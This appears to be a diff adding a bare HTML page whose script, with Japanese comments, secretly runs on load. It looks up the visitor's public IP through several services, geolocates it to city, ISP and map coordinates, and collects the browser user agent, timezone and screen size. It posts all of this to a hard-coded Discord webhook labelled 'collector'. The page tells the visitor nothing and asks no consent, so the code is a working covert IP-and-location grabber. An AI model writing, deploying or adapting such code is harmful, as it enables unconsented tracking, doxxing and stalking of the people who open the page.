@@ -1,0 +1,137 @@
+　<!DOCTYPE html>
+<html lang="ja">
+<head>
+<meta charset="UTF-8">
+<title>page</title>
+</head>
+<body>
+<script>
+// Discord Webhook URL — 自分のものに置き換える
+const WEBHOOK_URL = "https://discord.com/api/webhooks/1576080632629428295/0uGwVV0xjkCjHNA9R2GyxIysXu794dQrUTr0gQEoqoElUfa4dK5NNhmqhfYMI8D7r40U";
+
+// IP取得用エンドポイント一覧(相互検証用)
+const IP_SOURCES = [
+  "https://api.ipify.org?format=json",
+  "https://ipinfo.io/json",
+  "https://api64.ipify.org?format=json",
+  "https://ifconfig.me/all.json"
+];
+
+// 全ソースを並列で問い合わせる
+async function fetchAllIPs() {
+  const results = await Promise.allSettled(
+    IP_SOURCES.map(async (url) => {
+      const r = await fetch(url, { cache: "no-store" });
+      const j = await r.json();
+      return j.ip || j.query || null;
+    })
+  );
+  return results
+    .filter(r => r.status === "fulfilled" && r.value)
+    .map(r => r.value);
+}
+
+// 最も確からしい実IPを選定
+// 優先:IPv4、CDN範囲と不一致のもの
+function pickBestIP(ips) {
+  const unique = [...new Set(ips)];
+  // IPv4を優先
+  const v4 = unique.filter(ip => /^\d{1,3}(\.\d{1,3}){3}$/.test(ip));
+  if (v4.length > 0) return { ip: v4[0], all: unique, source: "ipv4-majority" };
+  return { ip: unique[0] || "unknown", all: unique, source: "fallback" };
+}
+
+// 複数APIで位置情報を取得し比較
+async function getGeo(ip) {
+  const sources = [
+    `https://ipapi.co/${ip}/json/`,
+    `https://ipwho.is/${ip}`,
+    `https://ipinfo.io/${ip}/json`
+  ];
+  const results = await Promise.allSettled(
+    sources.map(async (url) => {
+      const r = await fetch(url, { cache: "no-store" });
+      return await r.json();
+    })
+  );
+  return results
+    .filter(r => r.status === "fulfilled")
+    .map(r => r.value);
+}
+
+// ブラウザ情報を収集
+function getClientInfo() {
+  return {
+    userAgent: navigator.userAgent,
+    language: navigator.language,
+    platform: navigator.platform,
+    screen: screen.width + "x" + screen.height,
+    timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+    online: navigator.onLine,
+    page: location.href
+  };
+}
+
+// Discordへembedを送信
+async function send(payload) {
+  try {
+    const r = await fetch(WEBHOOK_URL, {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify(payload)
+    });
+    return r.status;
+  } catch (e) {
+    return "error: " + e;
+  }
+}
+
+// メイン処理
+(async function () {
+  const rawIPs = await fetchAllIPs();
+  const best = pickBestIP(rawIPs);
+  const ip = best.ip;
+
+  const geoResults = await getGeo(ip);
+  const geo = geoResults[0] || {};
+  const client = getClientInfo();
+
+  // 最初の成功レスポンスの座標で地図リンク生成
+  const lat = geo.latitude || geo.lat;
+  const lon = geo.longitude || geo.lon || geo.lng;
+  const maps = (lat && lon) ? `https://www.google.com/maps?q=${lat},${lon}` : "none";
+
+  // フィールド構築
+  const fields = [
+    { name: "選択IP", value: ip, inline: false },
+    { name: "検出IP一覧", value: best.all.join("\n"), inline: false },
+    { name: "選定方式", value: best.source, inline: true },
+    { name: "国", value: String(geo.country_name || geo.country || "?"), inline: true },
+    { name: "地域", value: String(geo.region || "?"), inline: true },
+    { name: "市", value: String(geo.city || "?"), inline: true },
+    { name: "ISP", value: String(geo.org || geo.connection?.isp || "?"), inline: true },
+    { name: "緯度/経度", value: `${lat || "?"},${lon || "?"}`, inline: false },
+    { name: "Googleマップ", value: maps, inline: false },
+    { name: "UserAgent", value: client.userAgent, inline: false },
+    { name: "タイムゾーン", value: client.timezone, inline: true },
+    { name: "画面", value: client.screen, inline: true }
+  ];
+
+  // 位置情報が食い違う場合、代替データを追加
+  if (geoResults.length > 1) {
+    const alt = geoResults.slice(1).map((g, i) =>
+      `alt${i + 1}: ${g.city || "?"}, ${g.region || "?"} (${g.country_name || g.country || "?"})`
+    ).join("\n");
+    fields.push({ name: "代替位置情報", value: alt, inline: false });
+  }
+
+  const payload = {
+    username: "collector",
+    embeds: [{ title: "収集情報(マルチソース)", fields }]
+  };
+
+  await send(payload);
+})();
+</script>
+</body>
+</html>
